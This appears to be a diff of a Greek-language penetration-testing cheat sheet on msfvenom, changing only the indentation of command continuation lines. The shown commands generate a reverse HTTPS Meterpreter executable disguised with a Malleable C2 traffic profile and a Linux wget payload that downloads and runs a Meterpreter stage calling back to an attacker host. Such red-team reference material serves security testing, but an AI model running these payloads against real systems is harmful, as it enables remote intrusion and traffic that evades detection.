@@ -32,8 +32,8 @@ PrependSetuid=True #Use this to create a shellcode that will execute something w
 Το Metasploit 6.5 πρόσθεσε την option `MALLEABLEC2` σε staged και stageless reverse HTTP(S) Meterpreter payloads. Το profile μπορεί να αλλάξει τα URIs, τα user agents, τα request/response headers, την τοποθέτηση του connection-ID και τα υποστηριζόμενα body encodings/wrappers. Τόσο το generated payload όσο και ο handler του πρέπει να φορτώνουν το **ίδιο local profile**. Το αρχικό request ενός staged payload για το Meterpreter stage δεν διαμορφώνεται, επομένως προτιμήστε ένα stageless payload, όπως το `windows/x64/meterpreter_reverse_https`, όταν απαιτείται και το πρώτο request να ταιριάζει με το profile.<sup>[[3]](#references)</sup>
 ```bash
 msfvenom -p windows/x64/meterpreter_reverse_https \
-LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
--f exe -o reverse_https.exe
+  LHOST=10.10.10.10 LPORT=443 MALLEABLEC2=/opt/profiles/web.profile \
+  -f exe -o reverse_https.exe
 ```
 Ρυθμίστε τον αντίστοιχο handler με το ίδιο payload και profile:<sup>[[3]](#references)</sup>
 ```text
@@ -157,8 +157,8 @@ msfvenom -p cmd/unix/reverse_bash LHOST=<Local IP Address> LPORT=<Local Port> -f
 Για παράδειγμα, δημιουργήστε μια εντολή Linux `wget` που ανακτά ένα x64 Meterpreter payload από τη θύρα 8080 και πραγματοποιεί σύνδεση επιστροφής στη θύρα 4444:<sup>[[2]](#references)</sup>
 ```bash
 msfvenom -p cmd/linux/http/x64/meterpreter/reverse_tcp \
-FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
-LHOST=10.10.10.10 LPORT=4444 -f raw
+  FETCH_COMMAND=WGET FETCH_SRVHOST=10.10.10.10 FETCH_SRVPORT=8080 \
+  LHOST=10.10.10.10 LPORT=4444 -f raw
 ```
 Ξεκινήστε το **fetch handler** με τις ίδιες ρυθμίσεις· φιλοξενεί το παραγόμενο ELF και εκκινεί επίσης τον handler για το served Meterpreter payload:<sup>[[2]](#references)</sup>
 ```text
